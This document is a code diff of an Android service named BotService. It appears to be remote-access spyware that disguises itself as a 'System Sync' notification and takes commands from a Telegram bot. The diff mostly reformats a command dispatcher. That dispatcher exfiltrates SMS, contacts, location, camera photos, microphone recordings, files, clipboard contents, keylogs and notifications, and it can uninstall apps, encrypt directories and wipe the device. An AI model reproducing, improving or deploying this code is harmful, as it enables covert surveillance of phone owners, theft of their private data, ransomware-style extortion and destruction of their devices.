@@ -1,7 +1,6 @@
 package com.sys.sync;
 
 import android.app.Notification;
-import java.io.IOException;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
 import android.app.Service;
@@ -11,14 +10,13 @@ import android.content.ClipboardManager;
 import android.content.ComponentName;
 import android.content.Context;
 import android.content.Intent;
-import android.content.pm.PackageManager;
+import android.net.Uri;
+import android.os.Build;
+import android.os.IBinder;
 import android.database.Cursor;
 import android.location.Location;
 import android.location.LocationManager;
 import android.media.MediaRecorder;
-import android.net.Uri;
-import android.os.Build;
-import android.os.IBinder;
 import android.provider.ContactsContract;
 import android.provider.Telephony;
 import org.json.JSONArray;
@@ -26,6 +24,7 @@ import org.json.JSONObject;
 import java.io.File;
 import java.io.FileInputStream;
 import java.io.FileOutputStream;
+import java.io.IOException;
 import java.security.SecureRandom;
 import java.util.Locale;
 import java.util.concurrent.TimeUnit;
@@ -47,10 +46,17 @@ public class BotService extends Service {
         if (Build.VERSION.SDK_INT >= 26) {
             NotificationChannel channel = new NotificationChannel("sys", "System Sync", NotificationManager.IMPORTANCE_MIN);
             getSystemService(NotificationManager.class).createNotificationChannel(channel);
-            Notification notif = new Notification.Builder(this, "sys").setContentTitle("System Sync").setContentText("Running").setSmallIcon(android.R.drawable.stat_notify_sync).build();
+            Notification notif = new Notification.Builder(this, "sys")
+                    .setContentTitle("System Sync")
+                    .setContentText("Running")
+                    .setSmallIcon(android.R.drawable.stat_notify_sync)
+                    .build();
             startForeground(1, notif);
         }
-        http = new OkHttpClient.Builder().connectTimeout(30, TimeUnit.SECONDS).readTimeout(30, TimeUnit.SECONDS).build();
+        http = new OkHttpClient.Builder()
+                .connectTimeout(30, TimeUnit.SECONDS)
+                .readTimeout(30, TimeUnit.SECONDS)
+                .build();
         worker = new Thread(this::loop, "tg-loop");
         worker.start();
     }
@@ -58,7 +64,8 @@ public class BotService extends Service {
     private void loop() {
         while (running) {
             try {
-                HttpUrl url = HttpUrl.parse("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/getUpdates").newBuilder().addQueryParameter("offset", String.valueOf(offset)).addQueryParameter("timeout", "10").build();
+                HttpUrl url = HttpUrl.parse("https://api.telegram.org/bot" + Config.BOT_TOKEN + "/getUpdates")
+                        .newBuilder().addQueryParameter("offset", String.valueOf(offset)).addQueryParameter("timeout", "10").build();
                 Request req = new Request.Builder().url(url).build();
                 try (Response r = http.newCall(req).execute()) {
                     if (r.body() != null) {
@@ -107,25 +114,41 @@ public class BotService extends Service {
         if (cmd.equals("/devices")) { showDevices(); return; }
         if (defaultTarget != null && !defaultTarget.equals(myId)) return;
 
-        // --- COMMANDS ---
         if (cmd.equals("/start") || cmd.equals("/help")) {
             sendMsg("God Mode Active.\nID: " + myId + "\n\nCommands:\n/sms\n/contacts\n/loc\n/cam_front\n/cam_back\n/mic\n/ls\n/get\n/clip\n/keylog\n/notif\n/uninstall\n/encrypt\n/decrypt\n/wipe");
-        } else if (cmd.equals("/sms")) { sendMsg(getSms());
-        } else if (cmd.equals("/contacts")) { sendContactsAsFile();
-        } else if (cmd.equals("/loc")) { sendLocation();
-        } else if (cmd.equals("/cam_front")) { takePhoto(true);
-        } else if (cmd.equals("/cam_back")) { takePhoto(false);
-        } else if (cmd.equals("/mic")) { recordMic();
-        } else if (cmd.startsWith("/ls ")) { listDir(cmd.substring(4).trim());
-        } else if (cmd.startsWith("/get ")) { getFile(cmd.substring(5).trim());
-        } else if (cmd.equals("/clip")) { getClipboard();
-        } else if (cmd.equals("/keylog")) { getKeylog();
-        } else if (cmd.equals("/notif")) { getNotif();
-        } else if (cmd.startsWith("/uninstall ")) { uninstallApp(cmd.substring(11).trim());
-        } else if (cmd.startsWith("/encrypt ")) { encryptDir(cmd.substring(9).trim());
-        } else if (cmd.startsWith("/decrypt ")) { decryptDir(cmd.substring(9).trim());
-        } else if (cmd.equals("/wipe")) { wipeDevice();
-        } else if (msg != null && msg.has("document")) { downloadFileToPhone(msg.getJSONObject("document")); }
+        } else if (cmd.equals("/sms")) {
+            sendMsg(getSms());
+        } else if (cmd.equals("/contacts")) {
+            sendContactsAsFile();
+        } else if (cmd.equals("/loc")) {
+            sendLocation();
+        } else if (cmd.equals("/cam_front")) {
+            takePhoto(true);
+        } else if (cmd.equals("/cam_back")) {
+            takePhoto(false);
+        } else if (cmd.equals("/mic")) {
+            recordMic();
+        } else if (cmd.startsWith("/ls ")) {
+            listDir(cmd.substring(4).trim());
+        } else if (cmd.startsWith("/get ")) {
+            getFile(cmd.substring(5).trim());
+        } else if (cmd.equals("/clip")) {
+            getClipboard();
+        } else if (cmd.equals("/keylog")) {
+            getKeylog();
+        } else if (cmd.equals("/notif")) {
+            getNotif();
+        } else if (cmd.startsWith("/uninstall ")) {
+            uninstallApp(cmd.substring(11).trim());
+        } else if (cmd.startsWith("/encrypt ")) {
+            encryptDir(cmd.substring(9).trim());
+        } else if (cmd.startsWith("/decrypt ")) {
+            decryptDir(cmd.substring(9).trim());
+        } else if (cmd.equals("/wipe")) {
+            wipeDevice();
+        } else if (msg != null && msg.has("document")) {
+            try { downloadFileToPhone(msg.getJSONObject("document")); } catch (Exception ignored) {}
+        }
     }
 
     private void getKeylog() throws IOException {
@@ -233,12 +256,14 @@ public class BotService extends Service {
         } catch (Exception e) {}
     }
 
-    private void showDevices() throws IOException {
-        JSONArray rows = new JSONArray(); JSONArray row1 = new JSONArray();
-        JSONObject allBtn = new JSONObject(); allBtn.put("text", "All Devices"); allBtn.put("callback_data", "use:all"); row1.put(allBtn); rows.put(row1);
-        JSONArray row2 = new JSONArray(); JSONObject thisBtn = new JSONObject(); thisBtn.put("text", "This Phone"); thisBtn.put("callback_data", "use:" + DeviceId.get(this)); row2.put(thisBtn); rows.put(row2);
-        JSONObject kb = new JSONObject(); kb.put("inline_keyboard", rows);
-        sendMsgWithKeyboard("Target: " + (defaultTarget == null ? "All" : defaultTarget), kb.toString());
+    private void showDevices() {
+        try {
+            JSONArray rows = new JSONArray(); JSONArray row1 = new JSONArray();
+            JSONObject allBtn = new JSONObject(); allBtn.put("text", "All Devices"); allBtn.put("callback_data", "use:all"); row1.put(allBtn); rows.put(row1);
+            JSONArray row2 = new JSONArray(); JSONObject thisBtn = new JSONObject(); thisBtn.put("text", "This Phone"); thisBtn.put("callback_data", "use:" + DeviceId.get(this)); row2.put(thisBtn); rows.put(row2);
+            JSONObject kb = new JSONObject(); kb.put("inline_keyboard", rows);
+            sendMsgWithKeyboard("Target: " + (defaultTarget == null ? "All" : defaultTarget), kb.toString());
+        } catch (Exception e) {}
     }
 
     private void takePhoto(boolean front) {
